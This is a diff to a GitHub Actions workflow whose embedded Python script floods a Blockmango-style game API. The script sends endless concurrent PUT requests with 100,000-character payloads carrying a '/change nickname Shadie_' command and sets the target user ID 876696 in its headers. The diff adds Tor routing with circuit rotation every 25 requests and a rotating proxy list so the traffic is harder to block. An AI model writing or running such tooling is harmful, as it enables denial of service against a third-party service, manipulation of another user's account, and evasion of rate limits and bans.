@@ -1,4 +1,4 @@
-name: Nickname Update 955320 (aiohttp)
+name: Nickname Update 876696 (aiohttp + proxy/tor)
 
 on:
   workflow_dispatch:
@@ -13,12 +13,18 @@ jobs:
         with:
           python-version: "3.12"
 
-      - name: Install aiohttp
-        run: python -m pip install --upgrade aiohttp
+      - name: Install dependencies
+        run: python -m pip install --upgrade aiohttp aiohttp-socks stem
 
-      - name: Run nickname update for 955320
+      - name: Run nickname update for 876696
         env:
           ACCESS_TOKEN: ${{ secrets.BMG_ACCESS_TOKEN }}
+          USE_TOR: "0"
+          TOR_SOCKS_URL: "socks5://127.0.0.1:9050"
+          TOR_CONTROL_HOST: "127.0.0.1"
+          TOR_CONTROL_PORT: "9051"
+          TOR_CONTROL_PASSWORD: ${{ secrets.TOR_CONTROL_PASSWORD }}
+          TOR_ROTATE_EVERY: "25"
         run: |
           python - <<'EOF'
           import asyncio
@@ -29,28 +35,76 @@ jobs:
           import re
           import aiohttp
 
+          try:
+              from aiohttp_socks import ProxyConnector
+              HAS_AIOHTTP_SOCKS = True
+          except ImportError:
+              HAS_AIOHTTP_SOCKS = False
+
+          try:
+              from stem import Signal
+              from stem.control import Controller
+              HAS_STEM = True
+          except ImportError:
+              HAS_STEM = False
+
           BASE = "https://blockmango-api-2020-9jsjss.onrender.com"
           UPDATE_PATH = "/user/api/v1/user/info"
 
           ACCESS_TOKEN = os.environ.get("ACCESS_TOKEN", "")
           TARGET_WORD = "Shadie"
           NICK_CMD = "/change nickname "
-          DETAILS_LEN = 100_000
-          TARGET_ID = "955320"
 
-          CONCURRENCY = 128
+          DETAILS_LEN = 100_000
+          MAX_HEADER_UID_LEN = 256
+          TARGET_ID = "876696"
+
+          PROXIES: list[str] = [
+              # "http://user:pass@host:port",
+              # "socks5://host:port",
+          ]
+
+          TOR_SOCKS_URL = os.environ.get("TOR_SOCKS_URL", "socks5://127.0.0.1:9050")
+          TOR_CONTROL_HOST = os.environ.get("TOR_CONTROL_HOST", "127.0.0.1")
+          TOR_CONTROL_PORT = int(os.environ.get("TOR_CONTROL_PORT", "9051"))
+          TOR_CONTROL_PASSWORD = os.environ.get("TOR_CONTROL_PASSWORD", "")
+          TOR_ROTATE_EVERY = int(os.environ.get("TOR_ROTATE_EVERY", "25"))
+
+          CONCURRENCY = 32
+          REQUEST_TIMEOUT_SEC = 20
 
           _SURROGATE_RE = re.compile(r"[\ud800-\udfff]")
           attempt_counter = itertools.count(1)
+          proxy_index_counter = itertools.count(0)
 
 
           def clean_str(val: str) -> str:
               return _SURROGATE_RE.sub("", val)
 
 
-          def gen_100k_details() -> str:
+          def trigger_tor_newnym() -> bool:
+              if not HAS_STEM:
+                  return False
+              try:
+                  with Controller.from_port(address=TOR_CONTROL_HOST, port=TOR_CONTROL_PORT) as ctrl:
+                      if TOR_CONTROL_PASSWORD:
+                          ctrl.authenticate(password=TOR_CONTROL_PASSWORD)
+                      else:
+                          ctrl.authenticate()
+                      ctrl.signal(Signal.NEWNYM)
+                  return True
+              except Exception:
+                  return False
+
+
+          def format_header_uid(base_uid: str) -> str:
+              cleaned = clean_str(base_uid).strip()
+              return cleaned[:MAX_HEADER_UID_LEN] if len(cleaned) > MAX_HEADER_UID_LEN else cleaned
+
+
+          def gen_details(length: int = DETAILS_LEN) -> str:
               prefix = f"{NICK_CMD}{TARGET_WORD}_"
-              budget = max(0, DETAILS_LEN - len(prefix))
+              budget = max(0, length - len(prefix))
               chunks: list[str] = []
               cur = 0
               idx = 0
@@ -65,13 +119,13 @@ jobs:
                   cur += len(digest)
                   idx += 1
               out = clean_str(prefix + "".join(chunks)[:budget])
-              if len(out) < DETAILS_LEN:
-                  out = (out + ("0" * DETAILS_LEN))[:DETAILS_LEN]
-              return out[:DETAILS_LEN]
+              if len(out) < length:
+                  out = (out + ("0" * length))[:length]
+              return out[:length]
 
 
-          def build_100k_details_payload() -> tuple[bytes, int]:
-              details_val = gen_100k_details()
+          def build_payload() -> tuple[bytes, int]:
+              details_val = gen_details(DETAILS_LEN)
               payload = {"details": details_val}
               raw_bytes = json.dumps(
                   payload,
@@ -81,11 +135,11 @@ jobs:
               return raw_bytes, len(details_val)
 
 
-          def make_headers(uid: str) -> dict[str, str]:
+          def make_headers(uid: str, token: str) -> dict[str, str]:
               return {
                   "userid": uid,
                   "userId": uid,
-                  "access-token": ACCESS_TOKEN,
+                  "access-token": token,
                   "packagename": "private",
                   "androidversion": "32",
                   "os": "android",
@@ -97,41 +151,83 @@ jobs:
               }
 
 
-          async def worker(session: aiohttp.ClientSession, uid: str) -> None:
-              headers = make_headers(uid)
-              timeout = aiohttp.ClientTimeout(total=8)
+          async def create_session_and_proxy(use_tor: bool) -> tuple[aiohttp.ClientSession, str | None]:
+              if use_tor and HAS_AIOHTTP_SOCKS:
+                  connector = ProxyConnector.from_url(TOR_SOCKS_URL, limit=CONCURRENCY, ttl_dns_cache=300)
+                  return aiohttp.ClientSession(connector=connector), None
+
+              chosen_proxy = PROXIES[next(proxy_index_counter) % len(PROXIES)] if PROXIES else None
+              if chosen_proxy and chosen_proxy.startswith("socks") and HAS_AIOHTTP_SOCKS:
+                  connector = ProxyConnector.from_url(chosen_proxy, limit=CONCURRENCY, ttl_dns_cache=300)
+                  return aiohttp.ClientSession(connector=connector), None
+
+              connector = aiohttp.TCPConnector(limit=CONCURRENCY, ttl_dns_cache=300)
+              return aiohttp.ClientSession(connector=connector), chosen_proxy
+
+
+          async def worker(uid: str, use_tor: bool) -> None:
+              timeout = aiohttp.ClientTimeout(total=REQUEST_TIMEOUT_SEC)
+              headers = make_headers(uid, ACCESS_TOKEN)
               while True:
-                  n = next(attempt_counter)
-                  raw_bytes, details_len = build_100k_details_payload()
+                  session, http_proxy = await create_session_and_proxy(use_tor)
                   try:
-                      async with session.put(
-                          BASE + UPDATE_PATH,
-                          headers=headers,
-                          data=raw_bytes,
-                          timeout=timeout,
-                      ) as resp:
-                          full_body = clean_str(await resp.text())
-                          print(
-                              f"[#{n}] uid={uid} details_len={details_len} bytes={len(raw_bytes)} "
-                              f"status={resp.status} resp_len={len(full_body)} body={full_body}",
-                              flush=True,
-                          )
-                  except Exception as exc:
-                      err_msg = clean_str(str(exc)).strip().replace("\r", " ").replace("\n", " ")
-                      print(
-                          f"[#{n}] uid={uid} details_len={details_len} bytes={len(raw_bytes)} ERR={err_msg}",
-                          flush=True,
-                      )
+                      async with session:
+                          n = next(attempt_counter)
+
+                          if use_tor and TOR_ROTATE_EVERY > 0 and (n % TOR_ROTATE_EVERY == 0):
+                              trigger_tor_newnym()
+
+                          raw_bytes, details_len = build_payload()
+                          proxy_tag = "tor" if use_tor else (http_proxy or "direct")
+
+                          try:
+                              async with session.put(
+                                  BASE + UPDATE_PATH,
+                                  headers=headers,
+                                  data=raw_bytes,
+                                  proxy=http_proxy,
+                                  timeout=timeout,
+                              ) as resp:
+                                  full_body = clean_str(await resp.text())
+                                  preview = (
+                                      full_body
+                                      if len(full_body) <= 300
+                                      else f"{full_body[:300]}... ({len(full_body)} chars)"
+                                  )
+                                  print(
+                                      f"[#{n}] via={proxy_tag} uid={uid} "
+                                      f"details_len={details_len} bytes={len(raw_bytes)} "
+                                      f"status={resp.status} resp_len={len(full_body)} body={preview}",
+                                      flush=True,
+                                  )
+                          except Exception as exc:
+                              err_type = type(exc).__name__
+                              err_msg = clean_str(str(exc)).strip().replace("\r", " ").replace("\n", " ")
+                              detail = f"{err_type}: {err_msg}" if err_msg else err_type
+                              print(
+                                  f"[#{n}] via={proxy_tag} uid={uid} "
+                                  f"details_len={details_len} bytes={len(raw_bytes)} ERR={detail}",
+                                  flush=True,
+                              )
+                  except Exception as outer_exc:
+                      print(f"[session-err] {type(outer_exc).__name__}: {outer_exc}", flush=True)
 
 
           async def main() -> None:
-              connector = aiohttp.TCPConnector(limit=CONCURRENCY, ttl_dns_cache=300)
-              async with aiohttp.ClientSession(connector=connector) as session:
-                  tasks = [
-                      asyncio.create_task(worker(session, TARGET_ID))
-                      for _ in range(CONCURRENCY)
-                  ]
-                  await asyncio.gather(*tasks)
+              uid = format_header_uid(TARGET_ID)
+              use_tor = os.environ.get("USE_TOR", "0") == "1"
+
+              print(
+                  f"uid={uid} proxies={len(PROXIES)} | tor={use_tor} "
+                  f"(stem={HAS_STEM}, socks={HAS_AIOHTTP_SOCKS}) | details_len={DETAILS_LEN}",
+                  flush=True,
+              )
+
+              tasks = [
+                  asyncio.create_task(worker(uid, use_tor))
+                  for _ in range(CONCURRENCY)
+              ]
+              await asyncio.gather(*tasks)
 
 
           if __name__ == "__main__":
